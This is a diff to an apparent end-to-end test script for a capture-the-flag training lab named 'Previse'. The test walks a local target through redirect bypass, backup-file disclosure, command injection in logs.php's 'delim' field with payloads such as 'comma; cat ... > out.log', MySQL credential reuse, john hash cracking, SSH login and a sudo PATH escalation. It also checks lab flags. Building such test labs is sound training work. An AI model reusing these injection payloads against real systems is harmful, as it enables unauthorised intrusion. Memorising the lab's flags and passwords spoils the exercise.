@@ -1,5 +1,6 @@
 #!/usr/bin/env python3
 import json
+import os
 import re
 import subprocess
 import tempfile
@@ -17,6 +18,9 @@ SSH_PORT = 12222
 TRAINING_PASSWORD = "ilovecody112235!"
 DB_PASSWORD = "previse-training-db-2026"
 MANIFEST = json.loads((LAB / "flags/releases/0.1.0.json").read_text())
+HTTP_RESPONSE_FLAG = MANIFEST["flags"]["http_response"]
+BACKUP_FLAG = MANIFEST["flags"]["backup"]
+WWW_DATA_FLAG = MANIFEST["flags"]["www_data"]
 USER_FLAG = MANIFEST["flags"]["user"]
 ROOT_FLAG = MANIFEST["flags"]["root"]
 
@@ -51,6 +55,7 @@ def main():
     assert unauth.status_code == 302
     assert unauth.headers.get("Location", "").endswith("login.php")
     assert "Add New Account" in unauth.text
+    assert HTTP_RESPONSE_FLAG in unauth.text, "protected 302 response did not disclose its review Flag"
 
     # The same missing termination lets an unauthenticated POST create an account.
     created = requests.post(
@@ -108,6 +113,8 @@ def main():
         assert DB_PASSWORD in config
         assert "function connectDB" in config
         assert "exec(" in archive.read("logs.php").decode("utf-8")
+        deployment_note = archive.read("deployment-notes.txt").decode("utf-8")
+        assert BACKUP_FLAG in deployment_note, "backup archive deployment note Flag is missing"
 
     # The ordinary log export works before testing the vulnerable parameter boundary.
     normal_export = session.post(BASE + "/logs.php", data={"delim": "comma"}, timeout=15)
@@ -123,6 +130,15 @@ def main():
     assert rce_response.status_code == 200
     assert b"uid=33(www-data)" in rce_response.content
 
+    # The service-identity Flag is outside DocumentRoot and readable only by www-data.
+    service_flag_response = session.post(
+        BASE + "/logs.php",
+        data={"delim": "comma; cat /var/www/.private/processing.flag > /var/www/out.log"},
+        timeout=15,
+    )
+    assert service_flag_response.status_code == 200
+    assert service_flag_response.content.decode("utf-8").strip() == WWW_DATA_FLAG
+
     # Use the disclosed MySQL credential through the same command-injection boundary.
     query = (
         "comma; mysql -uroot -p" + DB_PASSWORD
@@ -136,18 +152,21 @@ def main():
 
     # Offline recovery uses the target's MD5Crypt implementation and a tiny test wordlist.
     with tempfile.TemporaryDirectory() as temp:
-        hash_file = Path(temp) / "hashes.txt"
-        pot_file = Path(temp) / "john.pot"
+        home = Path(temp)
+        (home / ".john").mkdir()
+        hash_file = home / "hashes.txt"
         hash_file.write_text("m4lwhere:" + password_hash + "\n")
+        john_env = os.environ.copy()
+        john_env["HOME"] = str(home)
         subprocess.run(
             [
                 "john",
                 "--format=md5crypt-long",
-                "--pot=" + str(pot_file),
                 "--wordlist=" + str(LAB / "tests/wordlist.txt"),
                 str(hash_file),
             ],
             check=False,
+            env=john_env,
             stdout=subprocess.PIPE,
             stderr=subprocess.STDOUT,
             text=True,
@@ -157,10 +176,10 @@ def main():
                 "john",
                 "--show",
                 "--format=md5crypt-long",
-                "--pot=" + str(pot_file),
                 str(hash_file),
             ],
             check=False,
+            env=john_env,
             stdout=subprocess.PIPE,
             stderr=subprocess.STDOUT,
             text=True,
@@ -210,9 +229,8 @@ def main():
     ssh.close()
 
     print(
-        "Previse independent player E2E passed: HTTP redirect/auth boundary -> "
-        "backup disclosure -> command injection -> MySQL hash recovery -> "
-        "SSH User -> sudo PATH Root."
+        "Previse independent player E2E passed: protected HTTP response Flag -> backup Flag -> "
+        "www-data execution Flag -> MySQL hash recovery -> SSH User Flag -> sudo PATH Root Flag."
     )
 
 
